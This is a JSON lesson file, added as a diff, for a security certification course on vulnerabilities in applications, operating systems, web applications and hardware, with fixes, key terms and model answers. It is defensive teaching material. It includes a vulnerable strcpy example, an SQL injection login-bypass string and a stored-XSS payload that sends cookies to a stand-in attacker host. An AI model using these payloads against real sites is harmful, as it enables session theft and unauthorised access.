@@ -1,0 +1,265 @@
+{
+  "id": "L2.3a",
+  "objective_id": "2.3",
+  "title": "Vulnerabilities in applications, operating systems, the web and hardware",
+  "order": 1,
+  "estimated_minutes": 45,
+  "topics": [
+    "2.3.application",
+    "2.3.os-web",
+    "2.3.hardware"
+  ],
+  "learning_objectives": [
+    "Explain buffer overflow, memory injection, race conditions (time-of-check and time-of-use) and malicious updates, and tell them apart in a scenario or code exhibit.",
+    "Explain why operating system vulnerabilities are high impact and how they are managed.",
+    "Recognise SQL injection and cross-site scripting from log entries or code, and state the primary fix for each.",
+    "Describe firmware, end-of-life and legacy hardware vulnerabilities and appropriate compensating controls."
+  ],
+  "sections": [
+    {
+      "heading": "What a vulnerability is, and how this objective is organised",
+      "topics": [
+        "2.3.application",
+        "2.3.os-web",
+        "2.3.hardware"
+      ],
+      "body": "A **vulnerability** is a weakness that a threat actor can exploit to cause harm: a coding mistake, a design flaw, a missing patch, a weak setting. An **exploit** is the code or technique that takes advantage of it. Objective 2.3 asks you to *explain* the main families of vulnerability, so focus on what each one is, why it happens, how it shows up in a scenario, and the headline fix.\n\nThis lesson covers vulnerabilities in **applications**, **operating systems**, **web applications** and **hardware**. Lesson L2.3b covers virtualisation, cloud, supply chain, cryptographic, misconfiguration, mobile and zero-day vulnerabilities. Objective 2.4 later looks at the *attacks* and *indicators* that exploit these weaknesses; here the emphasis is on the weakness itself.\n\n> **Exam tip:** A good habit is to ask \"where is the flaw?\" for each scenario: in how a program handles memory, in timing, in how it gets updates, in the operating system, in how a web page treats input, or in the hardware and its firmware."
+    },
+    {
+      "heading": "Memory vulnerabilities: buffer overflow and memory injection",
+      "topics": [
+        "2.3.application"
+      ],
+      "body": "#### Buffer overflow\n\nPrograms store data in fixed-size areas of memory called **buffers**. A **buffer overflow** happens when a program writes more data into a buffer than it can hold, and the excess spills into adjacent memory. In languages such as C and C++ that do not check bounds automatically, this can overwrite other variables or, on the stack, the **return address** that tells the program where to continue after a function finishes. A carefully crafted input can overwrite that address so execution jumps to code the attacker chose. Results range from a crash (denial of service) to full code execution with the program's privileges.\n\n```c\nvoid save_name(char *input) {\n    char name[16];\n    strcpy(name, input);   /* copies until the end of input, ignoring the size of name */\n}\n```\n\nIf `input` is 200 characters long, `strcpy` keeps writing past the 16 bytes reserved for `name`. The fix is to check lengths (for example `snprintf` with the buffer size, which always terminates the string, or validating input length first; `strncpy` is a weaker choice because it can leave a string unterminated) or to use a memory-safe language.\n\nOperating systems and compilers add defences that make exploitation harder, though not impossible:\n\n- **Data Execution Prevention (DEP), also called NX**: marks memory such as the stack as non-executable.\n- **Address Space Layout Randomisation (ASLR)**: places code and data at unpredictable addresses, so the attacker cannot easily know where to jump.\n- **Stack canaries**: a secret value placed before the return address that is checked before the function returns; if it has changed, the program stops.\n\n#### Memory injection\n\n**Memory injection** is placing malicious code into the memory of a running, usually legitimate, process and getting that process to execute it. Common forms include **DLL injection** (forcing a process to load a malicious library) and **process hollowing** (starting a legitimate program, replacing its code in memory with malicious code, then letting it run). Because the malicious code runs inside a trusted process and may never be written to disk as a separate file, it can evade file-based antivirus and blend in with normal activity. This is a hallmark of **fileless malware**. Memory injection usually requires the attacker already to have code running on the system with enough privilege to access the target process; it is a way to hide, persist and escalate.\n\n| | Buffer overflow | Memory injection |\n|---|---|---|\n| Where is the flaw? | In the vulnerable program's handling of input (no bounds checking) | In the ability to write into and run code in another process's memory |\n| How does the attacker start? | Sends oversized, crafted input to the program | Already has some code running and targets a trusted process |\n| Typical goal | Crash the program or gain code execution | Hide inside a trusted process, evade detection, inherit its privileges |\n| Key defences | Bounds checking, safe functions, memory-safe languages, DEP, ASLR, canaries | Least privilege, endpoint detection and response (EDR) monitoring of process behaviour, application control, patching |\n\n*Scenario:* An EDR alert at a bank shows that the normal `explorer.exe` process has started making outbound connections to an unknown server. Investigation finds code in its memory that does not match the file on disk and was written there by a script launched from a phishing attachment. That is memory injection. Contrast: a web service crashes whenever a username longer than 1,000 characters is submitted, and a researcher shows the crash can be turned into code execution. That is a buffer overflow.\n\n> **Watch out:** Both involve memory and both can lead to code execution. Buffer overflow is about *overrunning a buffer with input*; memory injection is about *inserting code into another process*."
+    },
+    {
+      "heading": "Race conditions: time-of-check and time-of-use",
+      "topics": [
+        "2.3.application"
+      ],
+      "body": "A **race condition** occurs when the result of an operation depends on the timing or order of events that the program does not control, and an attacker can influence that timing. The classic form is **TOCTOU** (time-of-check to time-of-use):\n\n1. **Time-of-check (TOC):** the program checks a condition, such as \"does this user have permission to this file?\" or \"is the balance at least 50 GBP?\".\n1. A small gap follows.\n1. **Time-of-use (TOU):** the program acts on the earlier check, opening the file or debiting the balance.\n\nIf the attacker changes the state in the gap, the program acts on a check that is no longer true.\n\n```\nGift card balance: 50 GBP. Two redemption requests for 50 GBP arrive 5 ms apart.\n\nRequest 1: check balance (50 >= 50)  OK\nRequest 2: check balance (50 >= 50)  OK      <- checked before request 1 updated it\nRequest 1: deduct 50 -> balance 0, issue goods\nRequest 2: deduct 50 -> balance -50, issue goods\n```\n\nBoth requests passed the check before either used it, so 100 GBP of goods were issued from a 50 GBP card. Another classic example is a privileged program that checks that a temporary file is safe to write, after which the attacker swaps it for a link to a sensitive system file before the program writes to it.\n\nFixes make the check and use **atomic** (indivisible): database transactions with appropriate locking, file operations that act on an already-opened handle rather than re-checking a path, and server-side controls that serialise sensitive operations.\n\n> **Exam tip:** Look for words like *simultaneous*, *concurrent*, *at the same moment*, *between the check and*, or a result that should be impossible (a negative balance, a coupon used twice). Those point to a race condition, and the official names for the two moments are time-of-check (TOC) and time-of-use (TOU)."
+    },
+    {
+      "heading": "Malicious updates",
+      "topics": [
+        "2.3.application"
+      ],
+      "body": "Updates are trusted by design: they arrive from the vendor, often install automatically, and frequently run with high privileges. A **malicious update** abuses that trust to deliver malware. It can happen in several ways:\n\n- The **vendor's build or update infrastructure is compromised**, so attackers insert malicious code into a genuine update, which may even be correctly signed because it was signed by the vendor's own pipeline.\n- The application's **update mechanism is weak**: it downloads updates over unencrypted HTTP or does not verify a digital signature, so an attacker on the network path or controlling a hijacked update server can substitute their own package.\n- A **legitimate project is taken over**, for example an open-source package whose maintainer account is stolen, and a new version containing malware is published.\n\n*Scenario:* A manufacturer's network monitoring software receives its normal monthly update. Weeks later, investigators discover the update contained a backdoor inserted at the vendor's build server, and it was distributed to thousands of customers. The application's trusted update channel delivered the compromise.\n\nDefences include verifying code signatures and checksums, using only official update sources, testing updates in a staging environment before wide deployment, staged roll-outs, monitoring for unusual behaviour after updates, and asking vendors about the security of their build pipelines. Malicious updates are closely linked to the **software provider** supply chain vulnerability covered in L2.3b.\n\n> **Watch out:** Patching is still essential. The lesson is not to stop updating, but to verify updates and watch for abnormal behaviour afterwards."
+    },
+    {
+      "heading": "Operating system and web-based vulnerabilities: SQL injection and XSS",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "body": "#### Operating system (OS)-based\n\nThe operating system controls hardware, memory, processes and permissions, so OS flaws have a large blast radius. Typical OS-based vulnerabilities include kernel flaws that allow **privilege escalation** (an ordinary user gaining administrator or SYSTEM/root rights), remote code execution in network services built into the OS (such as file sharing), weak default permissions, and missing patches. OS vendors publish regular security updates (for example Microsoft's monthly release on the second Tuesday, often called Patch Tuesday). Managing OS vulnerabilities means timely patching, removing unneeded services and features, hardening configurations, and running users without administrator rights.\n\n#### Web-based: SQL injection (SQLi)\n\nMany web applications build database queries from user input. **SQL injection** occurs when that input is inserted directly into a Structured Query Language statement, so the attacker can change the query's logic.\n\n```\nLogin form, username field: ' OR '1'='1' --\n\nQuery built by the application:\nSELECT * FROM users WHERE username = '' OR '1'='1' --' AND password = '...'\n```\n\n`'1'='1'` is always true and `--` comments out the password check, so the query returns users without a valid password. SQLi can expose whole databases, modify or delete data, and sometimes run operating system commands.\n\nThe primary fix is **parameterised queries (prepared statements)**, where the query structure is fixed and user input is passed separately as data so it can never become SQL code. Input validation, least-privilege database accounts and web application firewalls add layers.\n\n#### Web-based: cross-site scripting (XSS)\n\n**Cross-site scripting** occurs when a web application includes untrusted input in the pages it sends to users without proper encoding, so an attacker's script runs **in the victim's browser** as if it came from the trusted site. It can steal session cookies, capture keystrokes, change page content or perform actions as the user.\n\n- **Stored (persistent) XSS:** the script is saved by the site (for example in a comment or profile) and runs for every visitor who views it.\n- **Reflected XSS:** the script is in a crafted link and is reflected back in the response, so the victim must click the link.\n- **DOM-based XSS:** client-side JavaScript writes untrusted data into the page unsafely.\n\n```\nComment submitted to a product review page:\nGreat kettle! <script>new Image().src='https://attacker.example/c?'+document.cookie</script>\n```\n\nPrimary defences are **context-aware output encoding** (so `<script>` is displayed as text, not executed), input validation, a **Content Security Policy (CSP)** restricting which scripts may run, and marking session cookies **HttpOnly** so scripts cannot read them.\n\n| | SQL injection | Cross-site scripting |\n|---|---|---|\n| What is injected? | SQL code | Script (usually JavaScript) |\n| Where does it execute? | On the database server | In other users' browsers |\n| Who is the direct victim? | The application's data | The site's users and their sessions |\n| Tell-tale input | `'`, `OR 1=1`, `--`, `UNION SELECT` | `<script>`, `onerror=`, `javascript:` |\n| Primary fix | Parameterised queries | Output encoding (plus CSP) |\n\n> **Exam tip:** Ask where the injected code runs. Database: SQLi. Browser of another user: XSS."
+    },
+    {
+      "heading": "Hardware vulnerabilities: firmware, end-of-life and legacy",
+      "topics": [
+        "2.3.hardware"
+      ],
+      "body": "#### Firmware\n\n**Firmware** is low-level software stored on a hardware component that controls how it works: a computer's UEFI or BIOS, a hard drive's controller, a network card, a router, a printer, an IoT sensor. Firmware vulnerabilities are serious because firmware runs before and beneath the operating system. Malware in firmware can survive reinstalling the operating system or even replacing the disk, and security tools running in the OS may not see it. Firmware is also patched less often: updates must come from the hardware vendor, may need a reboot or a site visit, and many devices never get updated at all.\n\nControls include applying vendor firmware updates, enabling **Secure Boot** and measured boot so only signed boot code runs, using hardware with signed firmware updates and a hardware root of trust, and including firmware in asset inventories and vulnerability scans. NIST SP 800-193 describes platform firmware resiliency: protecting, detecting corruption and recovering.\n\n#### End-of-life and legacy\n\n**End-of-life (EOL)** hardware or software has reached the end of the vendor's lifecycle: it is no longer sold and, crucially for security, **no longer receives updates or support**. Vendors use several related terms (end of sale, end of support, end of service life), but for the exam, EOL means the vendor will not fix new vulnerabilities.\n\n**Legacy** describes older systems that are still in use, often because a critical business process depends on them, replacement is expensive, or certification makes change difficult. A legacy system may still be supported, but it typically relies on older technology, older protocols and design assumptions, may not support modern security controls such as current encryption or MFA, and is often poorly documented.\n\n| | End-of-life | Legacy |\n|---|---|---|\n| Definition | Vendor has ended support; no more patches | Older system still in use because the organisation depends on it |\n| Still supported? | No | Sometimes |\n| Main risk | New vulnerabilities are never fixed | Outdated technology, weak protocols, cannot support modern controls, hard to replace |\n| Example | A firewall model the manufacturer stopped issuing updates for last year | A 20-year-old warehouse control system that only speaks an old unencrypted protocol |\n\nThe two often overlap: many legacy systems are also EOL. When they cannot be replaced, apply **compensating controls**: network segmentation and isolation, strict access control lists, removal of internet access, application allow listing, additional monitoring, and a documented risk acceptance with a replacement plan.\n\n*Scenario:* An NHS-style healthcare trust runs an MRI scanner whose control PC uses an operating system that the vendor stopped supporting years ago. The scanner's manufacturer has certified the device only with that configuration. The trust places it on an isolated VLAN with firewall rules permitting only the image archive server, disables internet access and monitors it closely. The system is both legacy and end-of-life, and segmentation is the compensating control.\n\n> **Exam tip:** If the scenario stresses \"the vendor no longer provides updates\", think end-of-life. If it stresses \"the business still depends on this old system\", think legacy."
+    }
+  ],
+  "exam_relevance": "Expect code or log exhibits as well as scenarios. `strcpy` into a small array, or a crash after very long input, suggests buffer overflow. Code running inside a trusted process with no matching file on disk suggests memory injection. Simultaneous requests producing an impossible result suggest a race condition (TOC/TOU). A compromise delivered through the normal update channel is a malicious update. `' OR 1=1 --` points to SQLi (fix: parameterised queries); `<script>` in stored or reflected content points to XSS (fix: output encoding, CSP). Firmware flaws survive OS reinstalls; end-of-life means no more vendor patches; legacy means old but still relied upon. Common confusions: buffer overflow versus memory injection, SQLi versus XSS, and end-of-life versus legacy.",
+  "misconceptions": [
+    {
+      "misconception": "XSS attacks the web server's database.",
+      "correction": "XSS runs attacker script in other users' browsers. Attacks that change database queries are SQL injection."
+    },
+    {
+      "misconception": "Input validation alone is the best fix for SQL injection.",
+      "correction": "Validation helps, but the primary fix is parameterised queries (prepared statements), which keep input as data so it can never become SQL code."
+    },
+    {
+      "misconception": "Reinstalling the operating system removes all malware.",
+      "correction": "Firmware-level malware (for example in UEFI) can survive an OS reinstall; firmware must be verified or reflashed."
+    },
+    {
+      "misconception": "Legacy and end-of-life mean the same thing.",
+      "correction": "End-of-life means the vendor no longer supports or patches the product. Legacy means old but still in use; a legacy system may or may not still be supported."
+    },
+    {
+      "misconception": "Signed updates are always safe.",
+      "correction": "If the vendor's build pipeline is compromised, a malicious update can be correctly signed. Signature checks are necessary but not sufficient."
+    }
+  ],
+  "key_terms": [
+    {
+      "term": "Vulnerability",
+      "definition": "A weakness in a system, application, process or configuration that a threat actor can exploit."
+    },
+    {
+      "term": "Buffer overflow",
+      "definition": "Writing more data to a fixed-size memory buffer than it can hold, overwriting adjacent memory and potentially allowing code execution."
+    },
+    {
+      "term": "Memory injection",
+      "definition": "Inserting malicious code into the memory of a running process, such as through DLL injection or process hollowing, so it runs under that process."
+    },
+    {
+      "term": "Race condition",
+      "definition": "A flaw where the outcome depends on the timing of events an attacker can influence."
+    },
+    {
+      "term": "Time-of-check (TOC)",
+      "definition": "The moment a program verifies a condition, such as permission or balance, before acting."
+    },
+    {
+      "term": "Time-of-use (TOU)",
+      "definition": "The moment a program acts on an earlier check; a TOCTOU flaw lets the state change between check and use."
+    },
+    {
+      "term": "Malicious update",
+      "definition": "An update delivered through a legitimate update channel that contains malware, due to a compromised vendor, hijacked update server or unverified update mechanism."
+    },
+    {
+      "term": "Operating system (OS)-based vulnerability",
+      "definition": "A flaw in the operating system, such as a kernel privilege escalation or vulnerable built-in service."
+    },
+    {
+      "term": "Structured Query Language injection (SQLi)",
+      "definition": "Inserting SQL code into input that the application places into a database query, altering the query's logic."
+    },
+    {
+      "term": "Cross-site scripting (XSS)",
+      "definition": "Injecting script into content a web application serves, so it runs in other users' browsers in the context of the trusted site."
+    },
+    {
+      "term": "Parameterised query",
+      "definition": "A database query with a fixed structure where user input is supplied separately as data; the primary defence against SQLi."
+    },
+    {
+      "term": "Content Security Policy (CSP)",
+      "definition": "An HTTP response header that restricts which scripts and resources a page may load, reducing the impact of XSS."
+    },
+    {
+      "term": "Firmware",
+      "definition": "Low-level software embedded in hardware, such as UEFI, device controllers and router software, that runs beneath the operating system."
+    },
+    {
+      "term": "End-of-life (EOL)",
+      "definition": "A product the vendor no longer supports, so no further security updates will be released."
+    },
+    {
+      "term": "Legacy",
+      "definition": "An older system still in use, often because the business depends on it, typically with outdated technology and weaker security capabilities."
+    },
+    {
+      "term": "DEP / ASLR",
+      "definition": "Data Execution Prevention marks memory regions as non-executable; Address Space Layout Randomisation places code and data at unpredictable addresses. Both hinder memory exploits."
+    },
+    {
+      "term": "Secure Boot",
+      "definition": "A UEFI feature that allows only boot components signed by trusted keys to run."
+    }
+  ],
+  "key_distinctions": [
+    {
+      "concepts": [
+        "Buffer overflow",
+        "Memory injection"
+      ],
+      "distinction": "Buffer overflow overruns a buffer with crafted input in a vulnerable program; memory injection inserts code into another running process to hide and run under it.",
+      "tags": [
+        "buffer-overflow",
+        "memory-injection"
+      ]
+    },
+    {
+      "concepts": [
+        "SQL injection",
+        "Cross-site scripting"
+      ],
+      "distinction": "SQLi injects SQL that runs on the database; XSS injects script that runs in other users' browsers.",
+      "tags": [
+        "sql-injection",
+        "cross-site-scripting"
+      ]
+    },
+    {
+      "concepts": [
+        "Time-of-check",
+        "Time-of-use"
+      ],
+      "distinction": "TOC is when a condition is verified; TOU is when the program acts on it. The vulnerability is the gap in which the state can change.",
+      "tags": [
+        "race-condition"
+      ]
+    },
+    {
+      "concepts": [
+        "End-of-life",
+        "Legacy"
+      ],
+      "distinction": "End-of-life means no more vendor support or patches; legacy means old but still relied upon, and may or may not be supported.",
+      "tags": [
+        "end-of-life",
+        "legacy-system"
+      ]
+    }
+  ],
+  "summary": "- Buffer overflow: input overruns a fixed buffer and overwrites adjacent memory; fix with bounds checking and memory-safe code, hinder with DEP, ASLR and canaries.\n- Memory injection: malicious code placed into a trusted running process (DLL injection, process hollowing); typical of fileless malware.\n- Race condition (TOC/TOU): state changes between check and use; fix with atomic operations and locking.\n- Malicious update: malware delivered through a trusted update channel; verify signatures, test, stage roll-outs.\n- OS-based flaws (privilege escalation, vulnerable services) have wide impact; patch and harden.\n- SQLi runs injected SQL on the database (fix: parameterised queries); XSS runs injected script in users' browsers (fix: output encoding, CSP).\n- Firmware flaws sit beneath the OS and survive reinstalls; use Secure Boot and vendor firmware updates.\n- End-of-life: no more patches. Legacy: old but still relied upon. Use compensating controls such as isolation.",
+  "explain_prompts": [
+    {
+      "prompt": "Explain the difference between SQL injection and cross-site scripting, including where the injected code runs and the primary fix for each.",
+      "model_answer": "SQL injection inserts SQL into input that the application places in a database query, so it runs on the database server and can read or change data; the primary fix is parameterised queries. XSS inserts script into content the site serves, so it runs in other users' browsers and can steal sessions; the primary fix is context-aware output encoding, supported by CSP and HttpOnly cookies."
+    },
+    {
+      "prompt": "Explain a time-of-check to time-of-use race condition using an everyday example.",
+      "model_answer": "A program checks a condition, such as a gift card having 50 GBP, then a moment later acts on it by issuing goods. If two requests both pass the check before either deducts the balance, both are approved and 100 GBP of goods are issued. The fix is to make the check and the update one atomic operation."
+    },
+    {
+      "prompt": "Explain why firmware vulnerabilities are harder to deal with than ordinary application vulnerabilities.",
+      "model_answer": "Firmware runs beneath the operating system, so malware there can survive OS reinstalls and hide from OS-level security tools. Fixes must come from the hardware vendor and are applied less often, sometimes requiring reboots or site visits, and many devices are never updated."
+    }
+  ],
+  "guide_refs": [
+    {
+      "pages": [
+        15,
+        16
+      ],
+      "section": "2.3 Vulnerabilities",
+      "coverage": "partial",
+      "note": "Lists SQL injection, XSS, buffer overflows, race conditions (TOC/TOU), OS vulnerabilities and firmware briefly. Memory injection, malicious update, and end-of-life versus legacy detail are taught here from supplementary sources."
+    }
+  ],
+  "supplementary_sources": [
+    {
+      "title": "OWASP Top 10",
+      "url": "https://owasp.org/www-project-top-ten/",
+      "used_for": "Injection and web application vulnerability categories"
+    },
+    {
+      "title": "OWASP SQL Injection",
+      "url": "https://owasp.org/www-community/attacks/SQL_Injection",
+      "used_for": "SQL injection mechanism and parameterised query defence"
+    },
+    {
+      "title": "OWASP Cross Site Scripting (XSS)",
+      "url": "https://owasp.org/www-community/attacks/xss/",
+      "used_for": "Stored, reflected and DOM-based XSS"
+    },
+    {
+      "title": "MITRE CWE-367: Time-of-check Time-of-use (TOCTOU) Race Condition",
+      "url": "https://cwe.mitre.org/data/definitions/367.html",
+      "used_for": "TOCTOU definition and examples"
+    },
+    {
+      "title": "MITRE CWE-120: Buffer Copy without Checking Size of Input",
+      "url": "https://cwe.mitre.org/data/definitions/120.html",
+      "used_for": "Classic buffer overflow"
+    },
+    {
+      "title": "MITRE ATT&CK T1055 Process Injection",
+      "url": "https://attack.mitre.org/techniques/T1055/",
+      "used_for": "Memory injection techniques such as DLL injection and process hollowing"
+    },
+    {
+      "title": "NIST SP 800-193, Platform Firmware Resiliency Guidelines",
+      "url": "https://csrc.nist.gov/pubs/sp/800/193/final",
+      "used_for": "Firmware protection, detection and recovery"
+    }
+  ]
+}
